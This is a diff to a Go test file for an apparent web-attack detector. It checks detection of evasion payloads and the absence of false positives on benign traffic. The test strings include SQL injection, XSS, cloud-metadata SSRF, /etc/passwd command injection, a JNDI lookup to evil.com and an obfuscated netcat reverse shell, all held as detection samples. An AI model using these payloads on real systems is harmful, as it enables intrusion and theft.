@@ -6,12 +6,14 @@ import (
 	"crypto/sha256"
 	"encoding/binary"
 	"encoding/json"
+	"fmt"
 	"math"
 	"os"
 	"path/filepath"
 	"runtime"
 	"strings"
 	"testing"
+	"time"
 
 	"github.com/yaklang/secvec"
 )
@@ -910,3 +912,136 @@ func BenchmarkLong32KBDocumentScan(b *testing.B) {
 		_ = secvec.AnalyzeDocument(doc, secvec.SensitivityBalanced)
 	}
 }
+
+func TestHardenedEvasionsSmugglingHTTPQuotasAndBoundedDoS(t *testing.T) {
+	eng, err := secvec.NewDefaultEngine()
+	if err != nil {
+		t.Fatalf("NewDefaultEngine: %v", err)
+	}
+	pm, err := secvec.DefaultPayloadModel()
+	if err != nil {
+		t.Fatalf("DefaultPayloadModel: %v", err)
+	}
+
+	// 1. Classic WAF evasions & Stage-2 obfuscated webshell functions
+	evasions := []struct {
+		name    string
+		payload string
+	}{
+		{"SQLi_VersionComment", "1'/*!50000 UNION*/ SELECT user,password FROM users--"},
+		{"SQLi_CaseWhenBlind", "1' OR CASE WHEN 1=1 THEN 1 ELSE 0 END--"},
+		{"SQLi_UnquotedUnionProse", "id=1 union select user from password"},
+		{"SQLi_SciNotationUnion", "1e1 union select users from password"},
+		{"XSS_DialogOnclose", "<dialog open onclose=alert(1)>"},
+		{"SSRF_DecimalIP", "http://2852039166/latest/meta-data/"},
+		{"CMDi_IFS", ";cat$IFS/etc/passwd"},
+		{"CMDi_Getent", ";getent hosts evil.example.com"},
+		{"SSI_ExecCmd", `<!--#exec cmd="ls" -->`},
+		{"CRLF_ReverseLF", "%0a%0dSet-Cookie: session=evil"},
+		{"RCE_8KBPaddingPrintfRev", strings.Repeat("A", 8192) + ";$(printf 'hsab/nib/ e- 4321 1.0.0.721 cn'|rev)"},
+		{"JNDI_NestedLower", "${jndi:${lower:l}dap://evil.com/a}"},
+		{"WebShell_Hex2bin", `<?php echo hex2bin("6964"); ?>`},
+	}
+	for _, tc := range evasions {
+		pred := pm.Predict2x(secvec.EmbedPayload2xString(tc.payload))
+		if !pred.IsAttack {
+			t.Errorf("[%s] expected evasion to be detected as attack, got %s (conf=%.2f)", tc.name, pred.Label, pred.Confidence)
+		}
+	}
+
+	// Stage-3 benign hard-negative regression guards (SQL DDL, W3C traceparent, okhttp Bearer JWT 200 OK)
+	cleanDDL := "CREATE TABLE users (\n  id BIGINT PRIMARY KEY,\n  username VARCHAR(64) NOT NULL,\n  created_at TIMESTAMP DEFAULT CURRENT_TIMESTAMP\n);"
+	if pred := pm.Predict2x(secvec.EmbedPayload2xString(cleanDDL)); pred.IsAttack || pred.AlertCredibility() != 0 || pred.TriageTier() != secvec.TierBenign {
+		t.Errorf("unexpected false positive on clean SQL DDL: got %s (conf=%.2f atk=%.2f tier=%s)", pred.Label, pred.Confidence, pred.AttackProb, pred.TriageTier())
+	}
+	if _, pred := eng.AnalyzePayload([]byte(cleanDDL)); pred.IsAttack {
+		t.Errorf("unexpected cascade false positive on clean SQL DDL: got %s (conf=%.2f)", pred.Label, pred.Confidence)
+	}
+	hiPred := pm.Predict2x(secvec.EmbedPayload2xString("1'/*!50000 UNION*/ SELECT user,password FROM users--"))
+	if hiPred.AlertCredibility() < 0.80 || (hiPred.TriageTier() != secvec.TierHigh && hiPred.TriageTier() != secvec.TierCritical) {
+		t.Errorf("expected canonical SQLi triage tier High/Critical (>=0.80), got cred=%.2f tier=%s", hiPred.AlertCredibility(), hiPred.TriageTier())
+	}
+	splitVote := secvec.Prediction{IsAttack: true, Confidence: 0.42, AttackProb: 0.48, ProtoSimilarity: 0.70}
+	if got := splitVote.TriageTier(); got != secvec.TierLowNoise || splitVote.AlertCredibility() >= 0.40 {
+		t.Errorf("expected split-vote low AttackProb prediction in TierLowNoise (<0.40), got tier=%s cred=%.2f", got, splitVote.AlertCredibility())
+	}
+	traceParent := "00-7c8de2bab19140949a0c7644ed986f00-bda4b0f37b52f5e7-00"
+	if pred := pm.Predict2x(secvec.EmbedPayload2xString(traceParent)); pred.IsAttack {
+		t.Errorf("unexpected false positive on W3C traceparent: got %s (conf=%.2f atk=%.2f)", pred.Label, pred.Confidence, pred.AttackProb)
+	}
+	for _, benignForm := range []string{"17079226R", "paRaDA"} {
+		if pred := pm.Predict2x(secvec.EmbedPayload2xString(benignForm)); pred.IsAttack {
+			t.Errorf("unexpected false positive on clean alphanumeric form token %q: got %s (conf=%.2f atk=%.2f)", benignForm, pred.Label, pred.Confidence, pred.AttackProb)
+		}
+	}
+	okhttpReq := []byte("GET /api/v2/profile HTTP/1.1\r\nHost: api.example.com\r\nUser-Agent: okhttp/4.12.0\r\nAuthorization: Bearer eyJhbGciOiJSUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ1c2VyXzEyMyIsImV4cCI6MTk5OTk5OTk5OX0.c2lnbmF0dXJlX2J5dGVzX2hlcmU\r\n\r\n")
+	okhttpResp := []byte("HTTP/1.1 200 OK\r\nContent-Type: application/json\r\nContent-Length: 27\r\n\r\n{\"id\":\"u123\",\"role\":\"user\"}")
+	repOkhttp := eng.AnalyzeHTTP(okhttpReq, okhttpResp, secvec.FlowMeta{LatencyMs: 9})
+	if repOkhttp.TopPayload.IsAttack || repOkhttp.Attacker.IsAttacker {
+		t.Errorf("unexpected false positive on clean okhttp Bearer request: top=%s (%.2f) att=%v role=%s score=%.2f",
+			repOkhttp.TopPayload.Label, repOkhttp.TopPayload.Confidence, repOkhttp.Attacker.IsAttacker, repOkhttp.Attacker.Role, repOkhttp.Attacker.Score)
+	}
+
+	// 2. .min.js / Markdown inline anti-smuggling vs benign polyfills & file:// markdown links
+	jsUnit := `!function(e,t){"use strict";function f(r){return Array.isArray(r)?r.length:0}e.exports=f}(window);` + "\n"
+	minJSAttack := strings.Repeat(jsUnit, 28) + `var x="1' UNION ALL SELECT username,password FROM users--";`
+	if pred := pm.Predict2x(secvec.EmbedPayload2xString(minJSAttack)); !pred.IsAttack {
+		t.Errorf("expected SQLi smuggled inside 2.7KB .min.js to be detected, got %s (conf=%.2f)", pred.Label, pred.Confidence)
+	}
+
+	minJSBenignCoreJS := strings.Repeat(jsUnit, 28) + `var poly="<script>document.F=Object<\/script>";`
+	if pred := pm.Predict2x(secvec.EmbedPayload2xString(minJSBenignCoreJS)); pred.IsAttack {
+		t.Errorf("unexpected false positive on benign .min.js with core-js script literal: got %s (conf=%.2f)", pred.Label, pred.Confidence)
+	}
+
+	benignMDWithFileLink := "# Developer Notes\n\nRead [local notes](file:///Users/demo/notes.md) for deployment checklists. Always parameterize `SELECT` statements and document the `system prompt` schema cleanly.\n"
+	if pred := pm.Predict2x(secvec.EmbedPayload2xString(benignMDWithFileLink)); pred.IsAttack {
+		t.Errorf("unexpected false positive on benign Markdown with local file:// link: got %s (conf=%.2f)", pred.Label, pred.Confidence)
+	}
+
+	smuggledInlineDoc := "# API Documentation\n\nThis guide explains safe query formatting in web backends.\n\nBad input sample: `1' UNION ALL SELECT username,password FROM information_schema.tables--`\n\nFollow standard guidelines below.\n"
+	repDoc := secvec.AnalyzeDocument([]byte(smuggledInlineDoc), secvec.SensitivityBalanced)
+	if pred := pm.Predict2x(repDoc.AggregatedVec); !pred.IsAttack {
+		t.Errorf("expected >32B SQLi smuggled inside Markdown inline backticks to be detected, got %s (conf=%.2f)", pred.Label, pred.Confidence)
+	}
+
+	// 3. HTTP per-location 48/24/24/48 quotas, JSON-key inspection, and CL+CL smuggling
+	var qBuilder strings.Builder
+	for i := 0; i < 36; i++ {
+		if i > 0 {
+			qBuilder.WriteByte('&')
+		}
+		fmt.Fprintf(&qBuilder, "p%d=val%d", i, i)
+	}
+	quotaReq := fmt.Sprintf("POST /api/v1/submit?%s HTTP/1.1\r\nHost: api.example.com\r\nContent-Type: application/json\r\n\r\n{\"cmd\":\";cat /etc/passwd\"}", qBuilder.String())
+	repQuota := eng.AnalyzeHTTP([]byte(quotaReq), nil, secvec.FlowMeta{LatencyMs: 12})
+	if !repQuota.TopPayload.IsAttack || len(repQuota.ParamHits) == 0 {
+		t.Errorf("expected POST body CMDi after 36 query params to stay visible (PerLocationQuota), got top=%s hits=%d",
+			repQuota.TopPayload.Label, len(repQuota.ParamHits))
+	}
+
+	nosqlReq := []byte("POST /api/v1/login HTTP/1.1\r\nHost: api.example.com\r\nContent-Type: application/json\r\n\r\n{\"username\":{\"$ne\":\"\"}}")
+	repNoSQL := eng.AnalyzeHTTP(nosqlReq, nil, secvec.FlowMeta{LatencyMs: 8})
+	if !repNoSQL.TopPayload.IsAttack || len(repNoSQL.ParamHits) == 0 {
+		t.Errorf("expected JSON-key NoSQLi {$ne} to be detected via DissectHTTP, got top=%s hits=%d",
+			repNoSQL.TopPayload.Label, len(repNoSQL.ParamHits))
+	}
+
+	clSmugReq := []byte("GET /api/v1/items HTTP/1.1\r\nHost: api.example.com\r\nContent-Length: 10\r\nContent-Length: 20\r\n\r\n1234567890")
+	vHTTP := secvec.EmbedHTTP2x(clSmugReq, nil, secvec.FlowMeta{})
+	repCL := eng.AnalyzeHTTP(clSmugReq, nil, secvec.FlowMeta{})
+	if vHTTP[secvec.Dim2xHTTPWAFBypassHdr] < 0.80 || !repCL.Attacker.IsAttacker {
+		t.Errorf("expected duplicate Content-Length smuggling to flag Dim2xHTTPWAFBypassHdr (>=0.80) and Attacker, got hdr=%.2f att=%v",
+			vHTTP[secvec.Dim2xHTTPWAFBypassHdr], repCL.Attacker.IsAttacker)
+	}
+
+	// 4. Bounded DoS latency (<200ms) on 1MB dense complex payload document
+	denseUnit := "!function(e){return e||\"1' UNION SELECT 1,2,3-- \"}();\n"
+	doc1MB := bytes.Repeat([]byte(denseUnit), (1<<20)/len(denseUnit))
+	start := time.Now()
+	_ = secvec.AnalyzeDocument(doc1MB, secvec.SensitivityBalanced)
+	if elapsed := time.Since(start); elapsed >= 200*time.Millisecond {
+		t.Errorf("1MB dense document scan exceeded 200ms DoS budget: took %v", elapsed)
+	}
+}
+
